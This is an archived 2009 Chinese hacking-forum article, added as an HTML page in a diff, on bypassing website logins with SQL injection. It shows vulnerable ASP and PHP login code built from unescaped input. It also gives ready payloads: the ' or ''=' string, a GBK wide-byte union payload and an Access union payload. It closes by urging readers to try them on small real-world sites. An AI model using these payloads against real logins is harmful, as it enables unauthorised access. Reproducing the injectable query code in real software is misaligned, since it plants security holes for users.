@@ -1,0 +1,193 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>新型万能登陆密码</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>新型万能登陆密码</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2009-08-17 05:12:05
+
+<br>
+
+浏览：3430
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">新型万能登陆密码</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2009-08-17 05:12:05</span>
+<span class="meta_comments"><a href="articles-1319.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">3430</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">最近风声紧，暂时不写新文章，拿两篇几个月前的老文章凑凑数。<br>
+<br>
+原创作者：oldjun<br>
+文章来源：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oldjun.com%2F" target="_blank">http://www.oldjun.com/</a><br>
+注：本文已经发表在《黑客手册》2009年05期<br>
+<br>
+本文章无技术含量，只是提供一个思路，思路来源于前不久暴出的那个ewebeditor2.16版本的上传漏洞。对于过滤了单引号或者做了post防注入的站点，此方法也无能为力了；但对于很多对登陆端没做处理的网站，此方法值得一试，尤其是你已经知道源码了却不能执行命令(ACCESS数据库)或者对方能报错( MYSQL数据库)。<br>
+<br>
+首先我们回顾下老的万能密码or漏洞的实现机制，先帖一段asp源码：<br>
+<br>
+---------------------------老的存在or漏洞的asp代码----------------------------------------<div id="code0"><pre><code class="vb">username = request.form("username")<br>
+password = request.form("password ")<br>
+set rs=server.createobject("adodb.recordset")<br>
+sql = "select * from admin where UserName='"&amp;username&amp;"' And PassWord='"&amp; password &amp;"'"<br>
+rs.open sql,conn,1,3</code></pre></div>--------------------------------------------------------------------------------------------------------<br>
+<br>
+将表单中的username和password数据分别赋值给username和password，执行<br>
+select * from admin where UserName='"&amp;username&amp;"' And PassWord='"&amp;password&amp;"' 语句<br>
+但如果被赋值的username是 ' or ''=' （password任意填写）则SQL语句变成了<br>
+select * from admin where UserName='' or ''='' And PassWord='123'<br>
+''=''条件成立，则语句成功找到管理表里首位的帐号身份验证登陆，因而成了or漏洞，除' or ''='以外，'or'='or' 啊什么的都可以，于是早年or漏洞形成了万能登陆密码。<br>
+<br>
+针对这种or漏洞，很多asp站点进行了改进，改进后的源码大致如下：<br>
+<br>
+---------------------------后来经过改进后的asp代码-----------------------------------------<div id="code1"><pre><code class="vb">username = request.form("username")<br>
+password = request.form("password ")<br>
+set rs=server.createobject("adodb.recordset")<br>
+sql = "select [password] from admin where UserName='"&amp;username&amp;"'"<br>
+rs.open sql,conn,1,3<br>
+If password = rs("password") then<br>
+…’登陆成功，文章来源：[url]http://www.oldjun.com/[/url]<br>
+End if</code></pre></div>--------------------------------------------------------------------------------------------------------<br>
+<br>
+现在很多asp站点的登陆页面都是这么写的，如果是mssql，还可以执行SQL语句；但如果是ACCESS，很多人应该都会望而却步了吧？其实在没有过滤单引号的情况下，我们还是可以用“万能密码”登陆进后台的。<br>
+<br>
+下面我们进入主题，讨论新型万能登陆密码，以php代码为例，由于字符集编码的问题，管理登陆端可以注入，先看源码：<br>
+<br>
+-----------存在字符集漏洞或者magic_quotes_gpc为off的php代码-------------------<div id="code2"><pre><code class="php">$row=$DB-&gt;query_first("SELECT * FROM admin WHERE username='$username'");<br>
+If($row){<br>
+if($password!=$row[password]) {<br>
+…..//成功，文章来源：[url]http://www.oldjun.com/[/url]<br>
+}else{<br>
+echo "用户名或密码错误!";<br>
+}<br>
+}else{<br>
+echo "用户名或密码错误!";<br>
+}</code></pre></div>--------------------------------------------------------------------------------------------------------<br>
+<br>
+由于字符集问题，我们可以注入，但由于回显都一样，所以猜不到数据。根据错误提示，我们发现管理表一共6列，password在第三列，于是我们构造如下用户名与密码：<br>
+Username=-1%cf' union select 1,1,1 as password,1,1,1 %23<br>
+Password=1<br>
+带入登陆框，sql语句为：<br>
+SELECT * FROM admin WHERE username='-1蟎' union select 1,1 as password,1,1,1,1<br>
+前面的用户名肯定不存在，于是select出来的password就是1了，就等于提交的password了，经测试，成功绕过验证。<br>
+<br>
+现在我们再回头看看之前改进过的asp登陆代码，我们该如何绕过呢，原理同上：<br>
+Username=-1' union select 1 as [password] from admin where '1'='1<br>
+Password=1<br>
+<br>
+呵呵，轻松绕过认证，到此为止大家知道该如何利用了吧，对于现在绝大多数的小asp站以及一定规模的php站点，大家不防试试这个万能密码~</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
